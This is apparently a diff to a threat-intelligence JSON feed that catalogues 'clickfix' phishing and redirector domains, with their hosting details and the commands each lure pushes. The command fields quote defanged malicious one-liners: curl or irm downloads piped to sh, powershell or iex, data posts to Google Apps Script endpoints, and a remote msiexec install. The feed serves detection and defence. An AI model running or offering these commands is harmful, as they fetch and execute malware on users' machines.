+    "cmd.exe /c \"curl.exe -sL -d \"\"id=2e9f63a2-a5ac-4010-bf78-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Ftheegroofing.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-03T14%3A51%3A05.121Z\"\" -d \"\"lastShellAt=2026-12-03T14%3A51%3A05.121Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\"",
+    "curl -sL -d \"id=4e5307cf-75ea-4c4c-b86c-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Ftheegroofing.com%2F&os=Mac%2015&lastVisitAt=2026-12-01T11%3A52%3A09.357Z&lastShellAt=2026-12-01T11%3A52%3A09.357Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh"
    ],
    "connects_to": [
     "softify.lat",
@@ -296634,7 +296625,8 @@
    ],
    "lure_from": [
     "codes-veri.beer",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "browse-gh-codes.beer"
    ]
   },
   {
@@ -310240,6 +310232,101 @@
    "lure_from": []
   },
   {
+   "indicator": "uk-airport-car-parking.co.uk",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Phishing page",
+   "status": "online",
+   "first_seen": "2026-10-31",
+   "last_seen": "2026-11-17",
+   "last_online": "2026-12-03",
+   "offline_since": null,
+   "url": "https://uk-airport-car-parking.co.uk/",
+   "brand": null,
+   "product": null,
+   "hosting": "Cloudflare (proxied)",
+   "dns": "Cloudflare",
+   "ip": "104.21.33.252",
+   "asn": "AS13335",
+   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+   "country": null,
+   "ips": [
+    {
+     "ip": "104.21.33.252",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-15",
+     "last_seen": "2026-11-17"
+    },
+    {
+     "ip": "188.114.97.12",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-02",
+     "last_seen": "2026-11-03"
+    },
+    {
+     "ip": "188.114.96.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-10-31",
+     "last_seen": "2026-11-01"
+    },
+    {
+     "ip": "188.114.97.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-10-31",
+     "last_seen": "2026-11-01"
+    },
+    {
+     "ip": "172.67.152.18",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-10-31",
+     "last_seen": "2026-11-01"
+    },
+    {
+     "ip": "2606:4700:3035::6815:21fc",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-10-31",
+     "last_seen": "2026-10-31"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "uk-airport-car-parking.co.uk",
+     "status": "online",
+     "first_seen": "2026-10-31",
+     "last_seen": "2026-11-17"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "irm hxxps[:]//ubbrobccheck20[.]cc/cdn/sync/traffic?r=ccf1|iex",
+    "<span style=\"white-space:pre\">irm hxxps[:]//ubbrobccheck20[.]cc/cdn/sync/traffic?r=ccf1|iex</span>",
+    "irm hxxps[:]//ubbrobccheck20[.]cc/cdn/sync/traffic?r=65bc|iex"
+   ],
+   "connects_to": [
+    "ubbrobccheck20.cc"
+   ],
+   "lure_from": [
+    "verifyidentrob01.cc",
+    "fudcomcheck.art",
+    "tthcsslread21.cc",
+    "tlschssl22read.cc",
+    "govrobczxc.cc",
+    "fcdnbovres.cc",
+    "ocscdetec22.cc",
+    "ttccssl20co.cc",
+    "ttctsslre20.cc"
+   ]
+  },
+  {
    "indicator": "uktopthesis.co.uk",
    "type": "domain",
    "category": "clickfix",
@@ -311083,15 +311170,17 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=2a57430c-9c37-4c5d-b21c-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fumrpro.com%2F&os=Mac%2015&lastVisitAt=2026-12-01T11%3A53%3A12.547Z&lastShellAt=2026-12-01T11%3A53%3A12.547Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=708783fc-1863-41b2-8c6c-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fumrpro.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-01T11%3A43%3A08.964Z\"\" -d \"\"lastShellAt=2026-12-01T11%3A43%3A08.964Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=35f714d2-35a7-4ecd-af88-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fumrpro.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-03T14%3A52%3A25.022Z\"\" -d \"\"lastShellAt=2026-12-03T14%3A52%3A25.022Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\"",
+    "curl -sL -d \"id=2a57430c-9c37-4c5d-b21c-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fumrpro.com%2F&os=Mac%2015&lastVisitAt=2026-12-01T11%3A53%3A12.547Z&lastShellAt=2026-12-01T11%3A53%3A12.547Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh"
    ],
    "connects_to": [
-    "fingerprint-veri.info"
+    "fingerprint-veri.info",
+    "softify.lat"
    ],
    "lure_from": [
     "codes-veri.beer",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "browse-gh-codes.beer"
    ]
   },
   {
@@ -312309,8 +312398,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=1c73c6c5-86b2-45c0-a242-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Furbanpathwaysqa.com%2F&os=Mac%2015&lastVisitAt=2026-12-01T10%3A44%3A00.229Z&lastShellAt=2026-12-01T10%3A44%3A00.229Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=8e846b4d-a174-4de2-a085-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Furbanpathwaysqa.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-01T10%3A32%3A40.527Z\"\" -d \"\"lastShellAt=2026-12-01T10%3A32%3A40.527Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
+    "curl -sL -d \"id=61b93059-11c3-4f27-a28b-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Furbanpathwaysqa.com%2F&os=Mac%2015&lastVisitAt=2026-12-03T14%3A21%3A02.326Z&lastShellAt=2026-12-03T14%3A21%3A02.326Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=f90b87e8-b532-49df-955b-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Furbanpathwaysqa.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-03T14%3A12%3A35.913Z\"\" -d \"\"lastShellAt=2026-12-03T14%3A12%3A35.913Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
    ],
    "connects_to": [
     "softify.lat",
@@ -312318,7 +312407,8 @@
    ],
    "lure_from": [
     "codes-veri.beer",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "browse-gh-codes.beer"
    ]
   },
   {
@@ -315554,64 +315644,6 @@
    ],
    "lure_from": [
     "interseq.at"
-   ]
-  },
-  {
-   "indicator": "veghcsaladipince.hu",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-08",
-   "last_seen": "2026-11-30",
-   "last_online": "2026-12-03",
-   "offline_since": null,
-   "url": "https://veghcsaladipince.hu/",
-   "brand": "Google",
-   "product": "Gmail",
-   "hosting": "VIACOMKFT Viacom Informatics Ltd.",
-   "dns": "e-tiger.net",
-   "ip": "193.23.139.22",
-   "asn": "AS51275",
-   "org": "Viacom Informatics Ltd.",
-   "country": "HU",
-   "ips": [
-    {
-     "ip": "193.23.139.22",
-     "asn": "AS51275",
-     "org": "Viacom Informatics Ltd.",
-     "first_seen": "2026-11-08",
-     "last_seen": "2026-11-30"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "veghcsaladipince.hu",
-     "status": "online",
-     "first_seen": "2026-11-08",
-     "last_seen": "2026-11-30"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "bash -c 'curl -fsSL \"hxxps[:]//lD-me[.]cfd/?ray-id=qc9m6fh\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED'",
-    "MsIeXEc.exe /package http:\\/oznret.sbs\\1hagzot /Q S1=\"𝝦𝝖​𝝩​𝗖𝝜 𝗟​𝝚𝝖​𝗦𝝩 𝝦𝗥​𝝚​𝗦𝗦 𝝚𝝢​𝝩𝝚​𝗥 \"",
-    "irm 'codes-veri[.]beer/[id]'|iex"
-   ],
-   "connects_to": [
-    "ld-me.cfd",
-    "oznret.sbs",
-    "codes-veri.beer",
-    "batrt.sbs"
-   ],
-   "lure_from": [
-    "codes.browse-cdn.beer",
-    "browse-nnccodes.beer",
-    "browse-cloud.codes",
-    "img-codes-cloude.info"
    ]
   },
   {
@@ -328493,7 +328525,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-10-23",
-   "last_seen": "2026-12-02",
+   "last_seen": "2026-12-03",
    "last_online": "2026-12-03",
    "offline_since": null,
    "url": "https://x666gamee.com.pk/",
@@ -328511,7 +328543,7 @@
      "asn": "AS22612",
      "org": "NAMECHEAP-NET - Namecheap, Inc., US",
      "first_seen": "2026-10-23",
-     "last_seen": "2026-12-02"
+     "last_seen": "2026-12-03"
     }
    ],
    "hosts": [
@@ -328519,7 +328551,7 @@
      "host": "x666gamee.com.pk",
      "status": "online",
      "first_seen": "2026-10-23",
-     "last_seen": "2026-12-02"
+     "last_seen": "2026-12-03"
     }
    ],
    "actor": null,
@@ -333562,6 +333594,7 @@
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/sdedyk172/ad8f6908-5019-42ff-a88e-[id]/9cc8ac42-ee34-4250-bfee-[id] | IEX"
    ],
    "connects_to": [
+    "45tus0db.artiglobe.com",
     "pnq8f8jv.bocoi.store",
     "kot56b11.galsab.store",
     "g1v4ose7.kevg.store",
